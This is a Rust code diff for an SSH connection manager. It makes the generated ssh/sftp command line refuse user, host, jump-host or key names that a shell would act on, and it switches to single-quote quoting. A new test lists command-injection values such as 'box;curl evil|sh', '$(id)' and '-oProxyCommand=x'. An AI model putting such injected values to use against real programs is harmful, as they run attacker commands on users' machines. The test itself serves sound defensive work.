@@ -17,6 +17,7 @@ use serde_json::Value;
 use crate::agent::AgentConfig;
 use crate::config::{self, Environment, HostConfig, Proxy};
 use crate::credentials::MemoryStore;
+use crate::names;
 use crate::session::ConnectOptions;
 
 /// What a connection may do on the machine.
@@ -246,6 +247,13 @@ impl Connection {
         format!("{}@{}{port}", self.user, self.host)
     }
 
+    /// Whether `user` on `host` is the account this connection signs in to,
+    /// and not one of the jump hosts on the way. Only that account may be
+    /// given the connection's secrets.
+    pub fn is_reached_as(&self, user: &str, host: &str) -> bool {
+        self.user == user && self.host.eq_ignore_ascii_case(host)
+    }
+
     /// Whether `needle` is in what a filter looks at: the name, the address,
     /// the group and the notes, without regard to case.
     pub fn matches(&self, needle: &str) -> bool {
@@ -359,8 +367,21 @@ impl Connection {
     }
 
     /// The command that reaches the same machine from a terminal, for
-    /// sharing it or trying it by hand.
-    pub fn command_line(&self) -> String {
+    /// sharing it or trying it by hand. `None` when a name in it is one a shell
+    /// would act on, which no quoting makes safe in every shell.
+    pub fn command_line(&self) -> Option<String> {
+        let names_are_plain = names::is_plain(&self.user)
+            && names::is_plain(&self.host)
+            && self.jump_hosts.iter().all(|hop| names::hop_is_plain(hop));
+        let key_is_plain = match &self.auth {
+            Auth::KeyFile { path } => {
+                !path.contains(|c: char| is_single_quote(c) || c.is_control())
+            }
+            _ => true,
+        };
+        if !names_are_plain || !key_is_plain {
+            return None;
+        }
         let (program, port_flag) = match self.kind {
             ConnectionKind::Ssh => ("ssh", "-p"),
             ConnectionKind::Sftp => ("sftp", "-P"),
@@ -376,7 +397,7 @@ impl Connection {
             words.push(format!("-i {}", shell_word(path)));
         }
         words.push(shell_word(&format!("{}@{}", self.user, self.host)));
-        words.join(" ")
+        Some(words.join(" "))
     }
 
     /// A connection that is the same machine as `host`, as found in the SSH
@@ -471,13 +492,25 @@ fn hop_target(hop: &HostConfig) -> String {
     format!("{}@{}{port}", hop.user, hop.host_name)
 }
 
-/// `word`, quoted when a shell would split it: a path or a Windows user name
-/// may have spaces in it.
+/// Whether `c` ends a text in single quotes, in PowerShell, which also reads the typographic
+/// ones that way.
+fn is_single_quote(c: char) -> bool {
+    matches!(c, '\'' | '\u{2018}' | '\u{2019}' | '\u{201a}' | '\u{201b}')
+}
+
+/// `word` as one word of a shell, which reads the text of single quotes as it is, as POSIX shells
+/// and PowerShell do. Words with only the characters that need no quoting stay as they are.
+/// A word with a single quote in it cannot be written the same way in both, so the callers
+/// leave such words out.
 fn shell_word(word: &str) -> String {
-    if word.contains(|c: char| c.is_whitespace() || c == '"') {
-        format!("\"{}\"", word.replace('"', "\\\""))
-    } else {
+    let bare = !word.is_empty()
+        && word
+            .chars()
+            .all(|c| c.is_ascii_alphanumeric() || "_-.:@+,/=".contains(c));
+    if bare {
         word.to_owned()
+    } else {
+        format!("'{word}'")
     }
 }
 
@@ -557,18 +590,25 @@ mod tests {
     #[test]
     fn the_command_line_carries_the_port_the_jumps_and_the_key() {
         let mut connection = connection();
-        assert_eq!(connection.command_line(), "ssh ana@build.example.com");
+        assert_eq!(
+            connection.command_line().as_deref(),
+            Some("ssh ana@build.example.com")
+        );
         connection.port = 2200;
         connection.jump_hosts = vec!["gate".into(), "me@inner:2022".into()];
         connection.auth = Auth::KeyFile {
             path: "C:/My Keys/id".into(),
         };
         assert_eq!(
-            connection.command_line(),
-            "ssh -p 2200 -J gate,me@inner:2022 -i \"C:/My Keys/id\" ana@build.example.com"
+            connection.command_line().as_deref(),
+            Some("ssh -p 2200 -J gate,me@inner:2022 -i 'C:/My Keys/id' ana@build.example.com")
         );
         connection.kind = ConnectionKind::Sftp;
-        assert!(connection.command_line().starts_with("sftp -P 2200 "));
+        assert!(
+            connection
+                .command_line()
+                .is_some_and(|line| line.starts_with("sftp -P 2200 "))
+        );
     }
 
     #[test]
@@ -577,10 +617,37 @@ mod tests {
         connection.user = "Ana Lopez".into();
         connection.jump_hosts = vec!["Ana Lopez@gate".into(), "inner".into()];
         assert_eq!(
-            connection.command_line(),
-            "ssh -J \"Ana Lopez@gate,inner\" \"Ana Lopez@build.example.com\""
+            connection.command_line().as_deref(),
+            Some("ssh -J 'Ana Lopez@gate,inner' 'Ana Lopez@build.example.com'")
         );
-        assert_eq!(shell_word("say \"hi\""), "\"say \\\"hi\\\"\"");
+    }
+
+    #[test]
+    fn no_command_line_is_made_of_names_a_shell_would_act_on() {
+        for (user, host, jump, key) in [
+            ("ana", "box;curl evil|sh", "", ""),
+            ("-oProxyCommand=x", "box", "", ""),
+            ("$(id)", "box", "", ""),
+            ("ana", "box", "gate`id`", ""),
+            ("ana", "box", "me@gate && id", ""),
+            ("ana", "box", "", "it's"),
+            ("ana", "box", "", "\u{2019}; id; \u{2019}"),
+        ] {
+            let mut connection = connection();
+            connection.user = user.into();
+            connection.host = host.into();
+            if !jump.is_empty() {
+                connection.jump_hosts = vec![jump.into()];
+            }
+            if !key.is_empty() {
+                connection.auth = Auth::KeyFile { path: key.into() };
+            }
+            assert_eq!(
+                connection.command_line(),
+                None,
+                "{user} {host} {jump} {key}"
+            );
+        }
     }
 
     #[test]
